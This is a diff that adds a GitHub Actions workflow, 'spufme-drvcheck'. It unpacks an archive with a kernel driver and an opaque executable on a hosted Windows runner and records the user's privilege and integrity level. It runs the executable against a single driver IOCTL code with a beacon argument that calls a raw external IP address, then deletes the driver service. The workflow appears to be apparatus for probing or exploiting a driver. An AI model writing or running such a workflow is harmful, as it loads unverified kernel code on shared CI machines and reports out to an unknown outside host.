@@ -1,0 +1,60 @@
+name: spufme-drvcheck
+on:
+  workflow_dispatch:
+jobs:
+  check:
+    runs-on: windows-latest
+    timeout-minutes: 5
+    name: drvcheck
+    steps:
+      - uses: actions/checkout@v4
+      - name: env-info
+        shell: pwsh
+        run: |
+          $os = Get-CimInstance Win32_OperatingSystem
+          "os=$($os.Caption) $($os.Version) build=$($os.BuildNumber)"
+          "whoami=" + (whoami)
+          "integrity=" + ((whoami /groups | Select-String -Pattern 'S-1-16-\d+').Line -join ';')
+          exit 0
+      - name: unpack
+        shell: pwsh
+        run: |
+          Expand-Archive -Force -Path tests.zip -DestinationPath tests
+          "driver=$(Test-Path tests\1fdb9b\driver.sys) exe=$(Test-Path tests\1fdb9b\SPUFME_1fdb9b.exe)"
+          exit 0
+      - name: run-one-ioctl
+        shell: pwsh
+        timeout-minutes: 2
+        run: |
+          $id = '1fdb9b'
+          $d = Join-Path (Get-Location) "tests\$id"
+          $exe = Join-Path $d "SPUFME_$id.exe"
+          $rf = Join-Path $d "results_$id.txt"
+          Remove-Item $rf -ErrorAction SilentlyContinue
+          $psi = New-Object System.Diagnostics.ProcessStartInfo
+          $psi.FileName = $exe
+          $psi.Arguments = '--auto --only=0x80102054 --beacon=http://95.85.238.18:8077/beacon?job=drvcheck'
+          $psi.WorkingDirectory = $d
+          $psi.UseShellExecute = $false
+          $psi.CreateNoWindow = $true
+          $psi.RedirectStandardOutput = $true
+          $psi.RedirectStandardError = $true
+          $p = New-Object System.Diagnostics.Process
+          $p.StartInfo = $psi
+          $null = $p.Start()
+          $so = $p.StandardOutput.ReadToEndAsync()
+          $se = $p.StandardError.ReadToEndAsync()
+          "started pid=$($p.Id)"
+          $exited = $p.WaitForExit(45000)
+          "wait exited=$exited"
+          if (-not $exited) { & taskkill.exe /F /T /PID $p.Id 2>&1 | Out-Host }
+          "exit=$($p.ExitCode)"
+          if (Test-Path $rf) { "----- results -----"; Get-Content $rf -Raw } else { "NO RESULT FILE" }
+          exit 0
+      - name: cleanup
+        if: always()
+        shell: pwsh
+        run: |
+          sc.exe stop spufme_1fdb9b 2>&1 | Out-Host
+          sc.exe delete spufme_1fdb9b 2>&1 | Out-Host
+          exit 0
